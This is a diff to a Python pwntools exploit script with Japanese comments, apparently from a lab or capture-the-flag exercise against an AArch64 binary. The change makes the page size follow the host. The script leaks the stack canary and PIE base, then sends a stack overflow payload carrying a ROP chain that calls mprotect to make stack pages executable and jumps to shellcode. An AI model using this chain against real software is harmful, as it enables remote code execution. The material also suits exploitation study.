@@ -7,6 +7,7 @@ from . import marker as stage_marker
 __NR_MPROTECT = 226
 PROT_READ_WRITE_EXEC = 7
 MAX_ATTEMPTS = 15
+PAGE_SIZE = os.sysconf("SC_PAGE_SIZE") if hasattr(os, "sysconf") else 0x1000
 
 
 def _leak_canary_and_x29_pie(io, elf):
@@ -86,19 +87,19 @@ def main() -> bool:
                 continue
             canary, x29, pie = leaked
 
-            # mprotect はページ単位なので、チェーンがページ境界を跨ぐ場合に備えて
-            # 次のページも一緒に外す。跨いでいなければ 2 回目は ENOMEM で無害。
-            page = x29 & ~0xFFF
+            # mprotect はページ単位なので、ホストのページサイズ（4KB/16KB/64KB）に合わせ、
+            # チェーンがページ境界を跨ぐ場合に備えて次のページも一緒に外す（T163）。
+            page = x29 & ~(PAGE_SIZE - 1)
             syms = {n: pie + addr for n, addr in elf.symbols.items()}
 
             def args(p, syms=syms):
-                return (p64(p) + p64(syms["gadget_set_x1"]) + p64(0x1000)
+                return (p64(p) + p64(syms["gadget_set_x1"]) + p64(PAGE_SIZE)
                         + p64(syms["gadget_set_x2"]) + p64(PROT_READ_WRITE_EXEC)
                         + p64(syms["gadget_set_x8"]) + p64(__NR_MPROTECT))
 
             chain = (p64(syms["gadget_set_x0"]) + args(page) + p64(syms["gadget_svc_next"])
                      + p64(syms["gadget_set_x0"]) + p64(0)             # ldp が 16 バイト食うぶんの埋め
-                     + args(page + 0x1000)
+                     + args(page + PAGE_SIZE)
                      + p64(syms["gadget_svc_jmp_sp"]) + sc)
             log.success(f"page={page:#x} pie={pie:#x} sc={x29 - 264 + 272 + len(chain) - len(sc):#x} (attempt {attempt})")
             io.send(b"A" * 256 + canary + b"B" * 8 + chain)
